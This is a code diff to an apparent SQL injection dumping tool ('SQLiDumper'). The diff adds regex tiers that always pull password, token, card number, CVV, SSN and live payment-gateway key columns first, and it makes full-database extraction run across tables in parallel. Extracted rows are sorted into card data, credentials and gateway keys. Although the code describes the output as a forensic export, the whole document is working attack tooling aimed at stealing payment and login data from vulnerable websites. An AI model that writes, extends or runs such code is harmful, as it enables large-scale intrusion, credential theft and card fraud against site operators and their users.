@@ -280,6 +280,59 @@ class SQLiDumper:
                     return category
         return None
     
+    # v7.0 D.4 — Tier-based column prioritization patterns
+    _COL_TIER1_RE = re.compile(
+        r'passw|passwd|pwd|secret|token|key|hash|card|cvv|cvc|ssn|credit'
+        r'|bearer|auth|stripe|paypal|braintree|sk_live|pk_live|api.?key'
+        r'|card.?number|card.?num|cc.?num|pan$|security.?code',
+        re.IGNORECASE,
+    )
+    _COL_TIER2_RE = re.compile(
+        r'user.?name|user|login|email|e.?mail|name|address|phone|account'
+        r'|billing|merchant|gateway|routing|iban|swift|bank',
+        re.IGNORECASE,
+    )
+    _COL_TIER4_RE = re.compile(
+        r'^id$|_id$|created.?at|updated.?at|modified|timestamp|sort.?order'
+        r'|position|rank|seq|auto.?incr|row.?num|uuid|guid',
+        re.IGNORECASE,
+    )
+
+    def _prioritize_columns(self, columns: List[str], cap: int = 20) -> List[str]:
+        """v7.0 D.4 — Smart column selection: order & cap by sensitivity tier.
+        
+        Tier 1 (always included): passwords, tokens, cards, secrets
+        Tier 2 (high priority):   usernames, emails, phones, billing
+        Tier 3 (normal):          everything else
+        Tier 4 (deprioritized):   auto-IDs, timestamps, sort orders
+        
+        Returns up to `cap` columns with Tier 1 & 2 always included even
+        if that pushes above cap (capped at total column count).
+        """
+        t1, t2, t3, t4 = [], [], [], []
+        for c in columns:
+            if self._COL_TIER1_RE.search(c):
+                t1.append(c)
+            elif self._COL_TIER2_RE.search(c):
+                t2.append(c)
+            elif self._COL_TIER4_RE.search(c):
+                t4.append(c)
+            else:
+                t3.append(c)
+        
+        # Tier 1 + 2 always included; fill remaining cap from Tier 3 then 4
+        result = t1 + t2
+        remaining = max(0, cap - len(result))
+        result += t3[:remaining]
+        remaining = max(0, cap - len(result))
+        result += t4[:remaining]
+        
+        if not result:
+            # Fallback: just return first cap columns
+            return columns[:cap]
+        
+        return result
+
     def _categorize_row(self, row: Dict[str, str]) -> Dict[str, List[Dict]]:
         """Categorize a data row into card_data, credentials, gateway_keys."""
         categorized = {"card_data": [], "credentials": [], "gateway_keys": []}
@@ -2135,6 +2188,7 @@ class SQLiDumper:
         page_size: int = 500,
         time_budget: int = 600,
         skip_junk: bool = True,
+        parallel_tables: int = 3,
     ) -> DumpedData:
         """
         Dump the ENTIRE database — every table, every column, every row.
@@ -2143,6 +2197,7 @@ class SQLiDumper:
         this extracts everything for full forensic export.
         
         Uses paginated extraction (LIMIT/OFFSET chunks) for large tables.
+        v7.0 D.3: Tables are dumped in parallel (bounded by parallel_tables).
         
         Args:
             sqli: Confirmed SQLi vulnerability
@@ -2152,6 +2207,7 @@ class SQLiDumper:
             page_size: Rows per extraction chunk
             time_budget: Total time budget in seconds
             skip_junk: Skip known junk tables (logs/sessions/cache)
+            parallel_tables: Max tables to dump concurrently (v7.0 D.3)
             
         Returns:
             DumpedData with all extracted database contents
@@ -2166,7 +2222,7 @@ class SQLiDumper:
         )
         
         logger.info(f"[FullDump] Starting full database dump for {sqli.url[:60]} "
-                    f"(budget={time_budget}s, max_tables={max_tables})")
+                    f"(budget={time_budget}s, max_tables={max_tables}, parallel={parallel_tables})")
         
         # 1. Enumerate ALL tables
         all_tables = await self.enumerate_tables(sqli, session)
@@ -2196,85 +2252,94 @@ class SQLiDumper:
         logger.info(f"[FullDump] Dumping {len(tables)}/{len(all_tables)} tables")
         
         total_rows = 0
-        
-        # 3. Enumerate columns + extract data for EVERY table
-        for table_idx, table in enumerate(tables, 1):
-            # Check time budget
-            elapsed = _time.monotonic() - _start
-            if elapsed > time_budget:
-                logger.info(f"[FullDump] Time budget exhausted ({elapsed:.0f}s) "
-                           f"after {table_idx - 1}/{len(tables)} tables, "
-                           f"{total_rows} rows total")
-                dump.raw_dumps.append(
-                    f"=== FULL DUMP TRUNCATED (time budget {time_budget}s) ===\n"
-                    f"Dumped {table_idx - 1}/{len(tables)} tables, {total_rows} total rows\n"
-                    f"Remaining tables: {', '.join(tables[table_idx - 1:])}"
-                )
-                break
-            
-            # 3a. Enumerate columns
-            columns = await self.enumerate_columns(sqli, table, session)
-            if not columns:
-                logger.debug(f"[FullDump] No columns for {table}, skipping")
+
+        # v7.0 D.3: Parallel table dumping — extract per-table logic into
+        # a coroutine and run bounded concurrently with asyncio.gather.
+        _table_sem = asyncio.Semaphore(parallel_tables)
+
+        async def _dump_single_table(table: str, table_idx: int) -> Tuple[str, List[Dict], List[str], int]:
+            """Dump a single table. Returns (table_name, rows, columns, row_count)."""
+            async with _table_sem:
+                # Check time budget
+                elapsed = _time.monotonic() - _start
+                if elapsed > time_budget:
+                    return (table, [], [], 0)
+
+                # 3a. Enumerate columns
+                columns = await self.enumerate_columns(sqli, table, session)
+                if not columns:
+                    logger.debug(f"[FullDump] No columns for {table}, skipping")
+                    return (table, [], [], 0)
+
+                # v7.0 D.4: Smart column selection — prioritize sensitive columns
+                extract_cols = self._prioritize_columns(columns)
+
+                # 3b. Paginated extraction
+                table_rows = []
+                offset = 0
+                empty_pages = 0
+
+                while True:
+                    if max_rows_per_table and len(table_rows) >= max_rows_per_table:
+                        logger.info(f"[FullDump] {table}: hit row limit ({max_rows_per_table})")
+                        break
+
+                    # Check time budget per-page too
+                    if _time.monotonic() - _start > time_budget:
+                        break
+
+                    remaining = page_size
+                    if max_rows_per_table:
+                        remaining = min(remaining, max_rows_per_table - len(table_rows))
+
+                    page_rows = await self.extract_data(
+                        sqli, table, extract_cols, session, limit=remaining
+                    )
+
+                    if not page_rows:
+                        empty_pages += 1
+                        if empty_pages >= 2:
+                            break
+                        break
+
+                    # Deduplicate: check if we got the same rows as last page
+                    if table_rows and page_rows:
+                        new_first = str(page_rows[0])
+                        old_first = str(table_rows[0]) if table_rows else ""
+                        if new_first == old_first and len(page_rows) == len(table_rows):
+                            logger.debug(f"[FullDump] {table}: pagination loop at row {offset}")
+                            break
+
+                    table_rows.extend(page_rows)
+                    offset += len(page_rows)
+
+                    if len(page_rows) < remaining:
+                        break
+
+                    await asyncio.sleep(0.05)
+
+                return (table, table_rows, columns, len(table_rows))
+
+        # Launch all table dumps concurrently (bounded by semaphore)
+        tasks = [
+            _dump_single_table(table, idx)
+            for idx, table in enumerate(tables, 1)
+        ]
+        table_results = await asyncio.gather(*tasks, return_exceptions=True)
+
+        # Process results
+        for i, tr in enumerate(table_results):
+            if isinstance(tr, Exception):
+                logger.warning(f"[FullDump] Table dump error: {tr}")
                 continue
-            
-            dump.tables[table] = columns
-            
-            # Cap columns at 30 to avoid excessively wide queries
-            extract_cols = columns[:30]
-            
-            # 3b. Paginated extraction
-            table_rows = []
-            offset = 0
-            empty_pages = 0
-            
-            while True:
-                if max_rows_per_table and len(table_rows) >= max_rows_per_table:
-                    logger.info(f"[FullDump] {table}: hit row limit ({max_rows_per_table})")
-                    break
-                
-                # Check time budget per-page too
-                if _time.monotonic() - _start > time_budget:
-                    break
-                
-                remaining = page_size
-                if max_rows_per_table:
-                    remaining = min(remaining, max_rows_per_table - len(table_rows))
-                
-                page_rows = await self.extract_data(
-                    sqli, table, extract_cols, session, limit=remaining
-                )
-                
-                if not page_rows:
-                    empty_pages += 1
-                    if empty_pages >= 2:
-                        break
-                    # For large offset, try adjusting
-                    break
-                
-                # Deduplicate: check if we got the same rows as last page
-                # (some injection methods don't support OFFSET reliably)
-                if table_rows and page_rows:
-                    # If first row of new page == first row of old page, we're stuck
-                    new_first = str(page_rows[0])
-                    old_first = str(table_rows[0]) if table_rows else ""
-                    if new_first == old_first and len(page_rows) == len(table_rows):
-                        logger.debug(f"[FullDump] {table}: pagination loop detected at row {offset}")
-                        break
-                
-                table_rows.extend(page_rows)
-                offset += len(page_rows)
-                
-                # If we got fewer rows than requested, we've fetched everything
-                if len(page_rows) < remaining:
-                    break
-                
-                await asyncio.sleep(0.05)  # Small delay between pages
-            
+
+            table_name, table_rows, columns, row_count = tr
+            if columns:
+                dump.tables[table_name] = columns
             if table_rows:
-                dump.data[table] = table_rows
-                total_rows += len(table_rows)
-                
+                dump.data[table_name] = table_rows
+                total_rows += row_count
+
                 # Categorize each row for cards/creds/keys
                 for row in table_rows:
                     cat = self._categorize_row(row)
@@ -2286,12 +2351,22 @@ class SQLiDumper:
                                 dump.credentials.extend(items)
                             elif ctype == "gateway_keys":
                                 dump.gateway_keys.extend(items)
-                
-                logger.info(f"[FullDump] {table}: {len(table_rows)} rows, "
-                           f"{len(extract_cols)} cols "
-                           f"({table_idx}/{len(tables)}, {total_rows} total)")
-            else:
-                logger.debug(f"[FullDump] {table}: 0 rows")
+
+                logger.info(f"[FullDump] {table_name}: {row_count} rows, "
+                           f"{len(columns)} cols ({i + 1}/{len(tables)}, {total_rows} total)")
+
+        # Check if we ran out of time
+        elapsed = _time.monotonic() - _start
+        if elapsed > time_budget:
+            dumped_tables = [t for t, rows, _, _ in table_results 
+                           if not isinstance(rows, Exception) and isinstance(t, str)]
+            remaining_tables = [t for t in tables if t not in dump.data]
+            if remaining_tables:
+                dump.raw_dumps.append(
+                    f"=== FULL DUMP TRUNCATED (time budget {time_budget}s) ===\n"
+                    f"Dumped {len(dump.data)}/{len(tables)} tables, {total_rows} total rows\n"
+                    f"Remaining tables: {', '.join(remaining_tables[:20])}"
+                )
         
         elapsed = _time.monotonic() - _start
         logger.info(f"[FullDump] Complete: {len(dump.data)} tables, "
